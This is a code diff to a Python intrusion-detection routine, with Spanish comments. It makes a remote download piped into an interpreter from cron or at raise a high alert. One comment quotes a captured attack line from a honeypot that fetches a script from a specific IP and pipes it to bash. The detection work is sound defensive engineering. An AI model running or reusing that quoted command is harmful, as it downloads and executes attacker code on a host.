@@ -1641,9 +1641,13 @@ def _hot_writable_script(ev: dict) -> bool:
     aprendió. Una unidad sin perfil (nueva, o de un solo uso de systemd-run) no tiene nada aprendido."""
     unit = ev.get("unit") or ""
     name = unit.rsplit("/", 1)[-1]
-    if _EXEC_FREE.match(name) or _OBSERVE_ONLY.match(name) or _SSHD_UNIT_RE.search(unit):
+    if _OBSERVE_ONLY.match(name) or _SSHD_UNIT_RE.search(unit):
         return False
     interp = _script_key(ev)
+    if _EXEC_FREE.match(name):
+        # cron y at lanzan lo que se les pida; una descarga pasada a un intérprete, no (señuelo HTV-FS01: el bot
+        # dejó en cron `curl -s 195.24.237.240/.x/black3 | bash` cada 30 min)
+        return interp.startswith("|") and interp not in _accepted_scripts(unit)
     if interp in _accepted_scripts(unit):
         return False
     s = _HOT.get(unit)
@@ -1786,9 +1790,9 @@ def _writable_script_known(s: dict | None, ev: dict, now: datetime, cfg: dict) -
     name = ev["unit"].rsplit("/", 1)[-1]
     if _OBSERVE_ONLY.match(name) or _SSHD_UNIT_RE.search(ev["unit"]):
         return True
-    if _EXEC_FREE.match(name):
-        ev["script_alert_only"] = True
     interp = _script_key(ev)
+    if _EXEC_FREE.match(name) and not interp.startswith("|"):
+        ev["script_alert_only"] = True   # un script de /tmp desde cron: aviso; una descarga a un intérprete: alto
     if interp in _accepted_scripts(ev["unit"]):
         return True
     if s is None or _TRANSIENT_RE.match(name):
